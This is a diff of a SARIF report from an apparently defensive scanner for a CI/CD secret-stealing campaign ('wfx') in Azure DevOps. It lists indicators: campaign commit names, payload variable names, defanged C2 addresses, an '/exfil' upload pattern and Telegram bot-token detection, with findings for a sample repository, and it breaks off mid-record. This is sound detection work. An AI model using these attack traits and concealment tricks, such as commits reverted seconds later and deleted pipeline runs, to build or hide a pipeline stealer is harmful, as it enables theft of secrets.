@@ -146,11 +146,11 @@
                 "text": "Probe PR 'docs: dependency audit notes'"
               },
               "fullDescription": {
-                "text": "Pull request with the exact campaign title (any status, including abandoned)."
+                "text": "Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Pull request with the exact campaign title (any status, including abandoned).",
-                "markdown": "**Git & Azure DevOps IOCs** - Pull request with the exact campaign title (any status, including abandoned)."
+                "text": "Git & Azure DevOps IOCs: Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history.",
+                "markdown": "**Git & Azure DevOps IOCs** - Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -198,11 +198,11 @@
                 "text": "Campaign commit messages"
               },
               "fullDescription": {
-                "text": "Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup'."
+                "text": "Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup' (exact first line), searched from the precursor wave on (24 Oct 2026)."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup'.",
-                "markdown": "**Git & Azure DevOps IOCs** - Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup'."
+                "text": "Git & Azure DevOps IOCs: Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup' (exact first line), searched from the precursor wave on (24 Oct 2026).",
+                "markdown": "**Git & Azure DevOps IOCs** - Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup' (exact first line), searched from the precursor wave on (24 Oct 2026)."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -250,11 +250,11 @@
                 "text": "Deleted / payload pipeline runs"
               },
               "fullDescription": {
-                "text": "Pipeline runs deleted in the window, runs that built a suspicious commit, and payload pipelines (build-audit-*.yml)."
+                "text": "Pipeline runs deleted in the window, run-number gaps (purged runs) next to suspicious commits, runs that built a suspicious commit, stealer output in run logs (memscan_files, exfil_no_runtime_vars, ...), and payload pipelines (build-audit-*.yml, 'Dependency Audit xxxx')."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Pipeline runs deleted in the window, runs that built a suspicious commit, and payload pipelines (build-audit-*.yml).",
-                "markdown": "**Git & Azure DevOps IOCs** - Pipeline runs deleted in the window, runs that built a suspicious commit, and payload pipelines (build-audit-*.yml)."
+                "text": "Git & Azure DevOps IOCs: Pipeline runs deleted in the window, run-number gaps (purged runs) next to suspicious commits, runs that built a suspicious commit, stealer output in run logs (memscan_files, exfil_no_runtime_vars, ...), and payload pipelines (build-audit-*.yml, 'Dependency Audit xxxx').",
+                "markdown": "**Git & Azure DevOps IOCs** - Pipeline runs deleted in the window, run-number gaps (purged runs) next to suspicious commits, runs that built a suspicious commit, stealer output in run logs (memscan_files, exfil_no_runtime_vars, ...), and payload pipelines (build-audit-*.yml, 'Dependency Audit xxxx')."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -276,11 +276,11 @@
                 "text": "Fake 'succeeded' statuses"
               },
               "fullDescription": {
-                "text": "Commit or PR statuses set to succeeded by a build service identity (System.AccessToken) on suspicious commits or probe PRs."
+                "text": "Statuses with the campaign description 'wfx', or set to succeeded by a build service identity (System.AccessToken), on suspicious commits or probe PRs."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Commit or PR statuses set to succeeded by a build service identity (System.AccessToken) on suspicious commits or probe PRs.",
-                "markdown": "**Git & Azure DevOps IOCs** - Commit or PR statuses set to succeeded by a build service identity (System.AccessToken) on suspicious commits or probe PRs."
+                "text": "Git & Azure DevOps IOCs: Statuses with the campaign description 'wfx', or set to succeeded by a build service identity (System.AccessToken), on suspicious commits or probe PRs.",
+                "markdown": "**Git & Azure DevOps IOCs** - Statuses with the campaign description 'wfx', or set to succeeded by a build service identity (System.AccessToken), on suspicious commits or probe PRs."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -292,7 +292,7 @@
                   "wfx-campaign",
                   "module-2"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -484,11 +484,11 @@
                 "text": "Payload strings"
               },
               "fullDescription": {
-                "text": "WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, b42d70a7aab9140ca19e8249."
+                "text": "WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, WF_TG_BOTS, WF_EXFIL_*, the .wfx-$$ staging folder and the callback tokens b42d70a7aab9140ca19e8249 / 15f44heehnax8jdf41yx."
               },
               "help": {
-                "text": "File & content IOCs: WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, b42d70a7aab9140ca19e8249.",
-                "markdown": "**File & content IOCs** - WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, b42d70a7aab9140ca19e8249."
+                "text": "File & content IOCs: WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, WF_TG_BOTS, WF_EXFIL_*, the .wfx-$$ staging folder and the callback tokens b42d70a7aab9140ca19e8249 / 15f44heehnax8jdf41yx.",
+                "markdown": "**File & content IOCs** - WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, WF_TG_BOTS, WF_EXFIL_*, the .wfx-$$ staging folder and the callback tokens b42d70a7aab9140ca19e8249 / 15f44heehnax8jdf41yx."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -614,11 +614,11 @@
                 "text": "Injected step names"
               },
               "fullDescription": {
-                "text": "Pipeline steps named like the injected ones (displayName 'Pass runtime', 'Restore cache j632')."
+                "text": "Steps named like the injected ones ('Pass runtime', 'Restore cache xxxx') and payload workflows named 'Dependency Audit xxxx'."
               },
               "help": {
-                "text": "File & content IOCs: Pipeline steps named like the injected ones (displayName 'Pass runtime', 'Restore cache j632').",
-                "markdown": "**File & content IOCs** - Pipeline steps named like the injected ones (displayName 'Pass runtime', 'Restore cache j632')."
+                "text": "File & content IOCs: Steps named like the injected ones ('Pass runtime', 'Restore cache xxxx') and payload workflows named 'Dependency Audit xxxx'.",
+                "markdown": "**File & content IOCs** - Steps named like the injected ones ('Pass runtime', 'Restore cache xxxx') and payload workflows named 'Dependency Audit xxxx'."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -640,11 +640,11 @@
                 "text": "Campaign C2 endpoints in code"
               },
               "fullDescription": {
-                "text": "194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), 127.0.0[.]1:1 in pipelines, scripts or history."
+                "text": "194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), the precursor 45.61.182[.]54 (8080/8081), the GhostAction-era 193.32.204[.]199 and 127.0.0[.]1:1 in pipelines, scripts or history."
               },
               "help": {
-                "text": "Network IOCs: 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), 127.0.0[.]1:1 in pipelines, scripts or history.",
-                "markdown": "**Network IOCs** - 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), 127.0.0[.]1:1 in pipelines, scripts or history."
+                "text": "Network IOCs: 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), the precursor 45.61.182[.]54 (8080/8081), the GhostAction-era 193.32.204[.]199 and 127.0.0[.]1:1 in pipelines, scripts or history.",
+                "markdown": "**Network IOCs** - 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), the precursor 45.61.182[.]54 (8080/8081), the GhostAction-era 193.32.204[.]199 and 127.0.0[.]1:1 in pipelines, scripts or history."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -666,11 +666,11 @@
                 "text": "Generic exfiltration pattern"
               },
               "fullDescription": {
-                "text": "Raw IP on port 8080, or a POST of a gzip tarball to /exfil."
+                "text": "Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil."
               },
               "help": {
-                "text": "Network IOCs: Raw IP on port 8080, or a POST of a gzip tarball to /exfil.",
-                "markdown": "**Network IOCs** - Raw IP on port 8080, or a POST of a gzip tarball to /exfil."
+                "text": "Network IOCs: Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil.",
+                "markdown": "**Network IOCs** - Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -770,11 +770,11 @@
                 "text": "Telegram bot tokens"
               },
               "fullDescription": {
-                "text": "Bot-token pattern (masked to first/last 4); unknown bot -> HIGH."
+                "text": "Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH."
               },
               "help": {
-                "text": "Telegram exfiltration: Bot-token pattern (masked to first/last 4); unknown bot -> HIGH.",
-                "markdown": "**Telegram exfiltration** - Bot-token pattern (masked to first/last 4); unknown bot -> HIGH."
+                "text": "Telegram exfiltration: Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH.",
+                "markdown": "**Telegram exfiltration** - Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -786,7 +786,7 @@
                   "wfx-campaign",
                   "module-5"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -1082,11 +1082,11 @@
                 "text": "AWS role assumption from pipeline OIDC"
               },
               "fullDescription": {
-                "text": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects."
+                "text": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>."
               },
               "help": {
-                "text": "Cloud persistence: AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects.",
-                "markdown": "**Cloud persistence** - AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects."
+                "text": "Cloud persistence: AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>.",
+                "markdown": "**Cloud persistence** - AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -1098,7 +1098,7 @@
                   "wfx-campaign",
                   "module-7"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -1776,11 +1776,11 @@
                 "text": "Probe PR 'docs: dependency audit notes'"
               },
               "fullDescription": {
-                "text": "Pull request with the exact campaign title (any status, including abandoned)."
+                "text": "Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Pull request with the exact campaign title (any status, including abandoned).",
-                "markdown": "**Git & Azure DevOps IOCs** - Pull request with the exact campaign title (any status, including abandoned)."
+                "text": "Git & Azure DevOps IOCs: Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history.",
+                "markdown": "**Git & Azure DevOps IOCs** - Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -1828,11 +1828,11 @@
                 "text": "Campaign commit messages"
               },
               "fullDescription": {
-                "text": "Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup'."
+                "text": "Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup' (exact first line), searched from the precursor wave on (24 Oct 2026)."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup'.",
-                "markdown": "**Git & Azure DevOps IOCs** - Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup'."
+                "text": "Git & Azure DevOps IOCs: Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup' (exact first line), searched from the precursor wave on (24 Oct 2026).",
+                "markdown": "**Git & Azure DevOps IOCs** - Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup' (exact first line), searched from the precursor wave on (24 Oct 2026)."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -1880,11 +1880,11 @@
                 "text": "Deleted / payload pipeline runs"
               },
               "fullDescription": {
-                "text": "Pipeline runs deleted in the window, runs that built a suspicious commit, and payload pipelines (build-audit-*.yml)."
+                "text": "Pipeline runs deleted in the window, run-number gaps (purged runs) next to suspicious commits, runs that built a suspicious commit, stealer output in run logs (memscan_files, exfil_no_runtime_vars, ...), and payload pipelines (build-audit-*.yml, 'Dependency Audit xxxx')."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Pipeline runs deleted in the window, runs that built a suspicious commit, and payload pipelines (build-audit-*.yml).",
-                "markdown": "**Git & Azure DevOps IOCs** - Pipeline runs deleted in the window, runs that built a suspicious commit, and payload pipelines (build-audit-*.yml)."
+                "text": "Git & Azure DevOps IOCs: Pipeline runs deleted in the window, run-number gaps (purged runs) next to suspicious commits, runs that built a suspicious commit, stealer output in run logs (memscan_files, exfil_no_runtime_vars, ...), and payload pipelines (build-audit-*.yml, 'Dependency Audit xxxx').",
+                "markdown": "**Git & Azure DevOps IOCs** - Pipeline runs deleted in the window, run-number gaps (purged runs) next to suspicious commits, runs that built a suspicious commit, stealer output in run logs (memscan_files, exfil_no_runtime_vars, ...), and payload pipelines (build-audit-*.yml, 'Dependency Audit xxxx')."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -1906,11 +1906,11 @@
                 "text": "Fake 'succeeded' statuses"
               },
               "fullDescription": {
-                "text": "Commit or PR statuses set to succeeded by a build service identity (System.AccessToken) on suspicious commits or probe PRs."
+                "text": "Statuses with the campaign description 'wfx', or set to succeeded by a build service identity (System.AccessToken), on suspicious commits or probe PRs."
               },
               "help": {
-                "text": "Git & Azure DevOps IOCs: Commit or PR statuses set to succeeded by a build service identity (System.AccessToken) on suspicious commits or probe PRs.",
-                "markdown": "**Git & Azure DevOps IOCs** - Commit or PR statuses set to succeeded by a build service identity (System.AccessToken) on suspicious commits or probe PRs."
+                "text": "Git & Azure DevOps IOCs: Statuses with the campaign description 'wfx', or set to succeeded by a build service identity (System.AccessToken), on suspicious commits or probe PRs.",
+                "markdown": "**Git & Azure DevOps IOCs** - Statuses with the campaign description 'wfx', or set to succeeded by a build service identity (System.AccessToken), on suspicious commits or probe PRs."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -1922,7 +1922,7 @@
                   "wfx-campaign",
                   "module-2"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -2114,11 +2114,11 @@
                 "text": "Payload strings"
               },
               "fullDescription": {
-                "text": "WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, b42d70a7aab9140ca19e8249."
+                "text": "WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, WF_TG_BOTS, WF_EXFIL_*, the .wfx-$$ staging folder and the callback tokens b42d70a7aab9140ca19e8249 / 15f44heehnax8jdf41yx."
               },
               "help": {
-                "text": "File & content IOCs: WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, b42d70a7aab9140ca19e8249.",
-                "markdown": "**File & content IOCs** - WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, b42d70a7aab9140ca19e8249."
+                "text": "File & content IOCs: WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, WF_TG_BOTS, WF_EXFIL_*, the .wfx-$$ staging folder and the callback tokens b42d70a7aab9140ca19e8249 / 15f44heehnax8jdf41yx.",
+                "markdown": "**File & content IOCs** - WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, WF_TG_BOTS, WF_EXFIL_*, the .wfx-$$ staging folder and the callback tokens b42d70a7aab9140ca19e8249 / 15f44heehnax8jdf41yx."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -2244,11 +2244,11 @@
                 "text": "Injected step names"
               },
               "fullDescription": {
-                "text": "Pipeline steps named like the injected ones (displayName 'Pass runtime', 'Restore cache j632')."
+                "text": "Steps named like the injected ones ('Pass runtime', 'Restore cache xxxx') and payload workflows named 'Dependency Audit xxxx'."
               },
               "help": {
-                "text": "File & content IOCs: Pipeline steps named like the injected ones (displayName 'Pass runtime', 'Restore cache j632').",
-                "markdown": "**File & content IOCs** - Pipeline steps named like the injected ones (displayName 'Pass runtime', 'Restore cache j632')."
+                "text": "File & content IOCs: Steps named like the injected ones ('Pass runtime', 'Restore cache xxxx') and payload workflows named 'Dependency Audit xxxx'.",
+                "markdown": "**File & content IOCs** - Steps named like the injected ones ('Pass runtime', 'Restore cache xxxx') and payload workflows named 'Dependency Audit xxxx'."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -2270,11 +2270,11 @@
                 "text": "Campaign C2 endpoints in code"
               },
               "fullDescription": {
-                "text": "194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), 127.0.0[.]1:1 in pipelines, scripts or history."
+                "text": "194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), the precursor 45.61.182[.]54 (8080/8081), the GhostAction-era 193.32.204[.]199 and 127.0.0[.]1:1 in pipelines, scripts or history."
               },
               "help": {
-                "text": "Network IOCs: 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), 127.0.0[.]1:1 in pipelines, scripts or history.",
-                "markdown": "**Network IOCs** - 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), 127.0.0[.]1:1 in pipelines, scripts or history."
+                "text": "Network IOCs: 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), the precursor 45.61.182[.]54 (8080/8081), the GhostAction-era 193.32.204[.]199 and 127.0.0[.]1:1 in pipelines, scripts or history.",
+                "markdown": "**Network IOCs** - 194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), the precursor 45.61.182[.]54 (8080/8081), the GhostAction-era 193.32.204[.]199 and 127.0.0[.]1:1 in pipelines, scripts or history."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -2296,11 +2296,11 @@
                 "text": "Generic exfiltration pattern"
               },
               "fullDescription": {
-                "text": "Raw IP on port 8080, or a POST of a gzip tarball to /exfil."
+                "text": "Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil."
               },
               "help": {
-                "text": "Network IOCs: Raw IP on port 8080, or a POST of a gzip tarball to /exfil.",
-                "markdown": "**Network IOCs** - Raw IP on port 8080, or a POST of a gzip tarball to /exfil."
+                "text": "Network IOCs: Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil.",
+                "markdown": "**Network IOCs** - Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -2400,11 +2400,11 @@
                 "text": "Telegram bot tokens"
               },
               "fullDescription": {
-                "text": "Bot-token pattern (masked to first/last 4); unknown bot -> HIGH."
+                "text": "Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH."
               },
               "help": {
-                "text": "Telegram exfiltration: Bot-token pattern (masked to first/last 4); unknown bot -> HIGH.",
-                "markdown": "**Telegram exfiltration** - Bot-token pattern (masked to first/last 4); unknown bot -> HIGH."
+                "text": "Telegram exfiltration: Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH.",
+                "markdown": "**Telegram exfiltration** - Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -2416,7 +2416,7 @@
                   "wfx-campaign",
                   "module-5"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -2712,11 +2712,11 @@
                 "text": "AWS role assumption from pipeline OIDC"
               },
               "fullDescription": {
-                "text": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects."
+                "text": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>."
               },
               "help": {
-                "text": "Cloud persistence: AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects.",
-                "markdown": "**Cloud persistence** - AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects."
+                "text": "Cloud persistence: AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>.",
+                "markdown": "**Cloud persistence** - AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -2728,7 +2728,7 @@
                   "wfx-campaign",
                   "module-7"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -3235,19 +3235,19 @@
           "ruleId": "M2.4",
           "level": "error",
           "message": {
-            "text": "Sandwich commit: 'chore: add ci helper' reverted by 'ci: restore' after 40s - Payload commit be9da34ed9bb changed .ci-a4oytg.sh, azure-pipelines.yml, package.json; c1129d829f07 restored the previous content (full revert). A push of the payload commit triggers workflows before the revert."
+            "text": "Sandwich commit: 'chore: add ci helper' reverted by 'ci: restore' after 40s - Payload commit 10e4bffc73ac changed .ci-a4oytg.sh, azure-pipelines.yml, package.json; 0232aabe8bda restored the previous content (full revert). A push of the payload commit triggers workflows before the revert."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "adc9640222bc30b7"
+            "wfxLoot/v1": "510ae9040e18d428"
           },
           "properties": {
             "severity": "critical",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "git history",
             "time": "2026-11-15T03:00:00Z",
-            "evidence": "be9da34ed9bb chore: add ci helper -> c1129d829f07 ci: restore",
-            "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d"
+            "evidence": "10e4bffc73ac chore: add ci helper -> 0232aabe8bda ci: restore",
+            "url": "https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401"
           },
           "locations": [
             {
@@ -3264,17 +3264,17 @@
           "ruleId": "M2.5",
           "level": "error",
           "message": {
-            "text": "Pipeline 'CI' ran on suspicious commit 17c3aef7bf6a - Run 20261116.1 (individualCI, None) - the payload executed with this pipeline's secrets."
+            "text": "Pipeline 'CI' ran on suspicious commit 0232aabe8bda - Run 20261115.2 (individualCI, None) - the payload executed with this pipeline's secrets."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "bf9ecbb7fb694b57"
+            "wfxLoot/v1": "15390f7209238331"
           },
           "properties": {
             "severity": "critical",
             "repo": "acme/web/infected",
-            "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+            "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
             "source": "Azure DevOps pipeline runs",
-            "time": "2026-11-16T10:00:05Z"
+            "time": "2026-11-15T03:00:45Z"
           },
           "locations": [
             {
@@ -3291,15 +3291,15 @@
           "ruleId": "M2.5",
           "level": "error",
           "message": {
-            "text": "Pipeline 'CI' ran on suspicious commit be9da34ed9bb - Run 20261115.1 (individualCI, succeeded) - the payload executed with this pipeline's secrets."
+            "text": "Pipeline 'CI' ran on suspicious commit 10e4bffc73ac - Run 20261115.1 (individualCI, succeeded) - the payload executed with this pipeline's secrets."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "feed702d1e2e0b51"
+            "wfxLoot/v1": "05cbe8cb454fc3fe"
           },
           "properties": {
             "severity": "critical",
             "repo": "acme/web/infected",
-            "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
             "source": "Azure DevOps pipeline runs",
             "time": "2026-11-15T03:00:02Z",
             "url": "https://dev.azure.com/acme/web/_build/results?buildId=100"
@@ -3319,16 +3319,70 @@
           "ruleId": "M2.5",
           "level": "error",
           "message": {
-            "text": "Pipeline 'CI' ran on suspicious commit c1129d829f07 - Run 20261115.2 (individualCI, None) - the payload executed with this pipeline's secrets."
+            "text": "Pipeline 'CI' ran on suspicious commit 7afd922043e6 - Run 20261116.1 (individualCI, None) - the payload executed with this pipeline's secrets."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "48823217dd4fcaf1"
+            "wfxLoot/v1": "ce0b361e76834f8b"
           },
           "properties": {
             "severity": "critical",
             "repo": "acme/web/infected",
-            "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+            "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
             "source": "Azure DevOps pipeline runs",
+            "time": "2026-11-16T10:00:05Z"
+          },
+          "locations": [
+            {
+              "logicalLocations": [
+                {
+                  "fullyQualifiedName": "acme/web/infected",
+                  "kind": "module"
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "M2.5",
+          "level": "error",
+          "message": {
+            "text": "Run 20261115.2 of 'CI' deleted by release-bot - Deleted 2026-11-15T03:30:00Z; it was queued right after: suspicious commit 10e4bffc73ac; payload pipeline build-audit-x1y2z3.yml; payload pipeline 'Dependency Audit k3x9'; suspicious commit 0232aabe8bda. Deleting the run hides the payload's execution and logs."
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "df6f00b444ea76ab"
+          },
+          "properties": {
+            "severity": "critical",
+            "repo": "acme/web/infected",
+            "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
+            "source": "Azure DevOps pipeline runs (deleted)",
+            "time": "2026-11-15T03:30:00Z"
+          },
+          "locations": [
+            {
+              "logicalLocations": [
+                {
+                  "fullyQualifiedName": "acme/web/infected",
+                  "kind": "module"
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "M2.5",
+          "level": "error",
+          "message": {
+            "text": "Run-number gap in 'CI': 20261115.3 missing - Runs 20261115.2 (2026-11-15T03:00:45Z) and 20261115.4 (2026-11-15T03:40:00Z) exist, but 1 run(s) between them are gone - deleted and purged, or removed by a retention policy. Suspicious activity in that interval: suspicious commit 10e4bffc73ac; payload pipeline build-audit-x1y2z3.yml; payload pipeline 'Dependency Audit k3x9'; suspicious commit 0232aabe8bda."
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "3ac4f31807d4dd4b"
+          },
+          "properties": {
+            "severity": "critical",
+            "repo": "acme/web/infected",
+            "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
+            "source": "Azure DevOps pipeline runs (run numbers)",
             "time": "2026-11-15T03:00:45Z"
           },
           "locations": [
@@ -3346,17 +3400,46 @@
           "ruleId": "M2.5",
           "level": "error",
           "message": {
-            "text": "Run 20261115.2 of 'CI' deleted by release-bot - Deleted 2026-11-15T03:30:00Z; it was queued right after: suspicious commit be9da34ed9bb; payload pipeline /build-audit-x1y2z3.yml; suspicious commit c1129d829f07. Deleting the run hides the payload's execution and logs."
+            "text": "Stealer output in the log of run 20261115.1, log 2: memscan_files, archive_bytes, exfil_no_runtime_vars - The payload's progress lines (memory scan, cloud token attempts, archive size, delivery) are in this job log: it executed on the agent with this pipeline's secrets."
           },
           "partialFingerprints": {
-            "wfxLoot/v1": "b01fb8c5a064e03c"
+            "wfxLoot/v1": "07d399b3229a477a"
           },
           "properties": {
             "severity": "critical",
             "repo": "acme/web/infected",
-            "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
-            "source": "Azure DevOps pipeline runs (deleted)",
-            "time": "2026-11-15T03:30:00Z"
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+            "source": "pipeline logs",
+            "url": "https://dev.azure.com/acme/web/_build/results?buildId=100"
+          },
+          "locations": [
+            {
+              "logicalLocations": [
+                {
+                  "fullyQualifiedName": "acme/web/infected",
+                  "kind": "module"
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "M2.6",
+          "level": "error",
+          "message": {
+            "text": "Status 'ci/audit' with the campaign description 'wfx' on commit 10e4bffc73ac - State pending, created 2026-11-15T03:00:21Z by release-bot@acme.test: the payload writes this status."
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "b2db3b95e58db393"
+          },
+          "properties": {
+            "severity": "critical",
+            "repo": "acme/web/infected",
+            "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+            "source": "Azure DevOps statuses",
+            "time": "2026-11-15T03:00:21Z",
+            "evidence": "wfx",
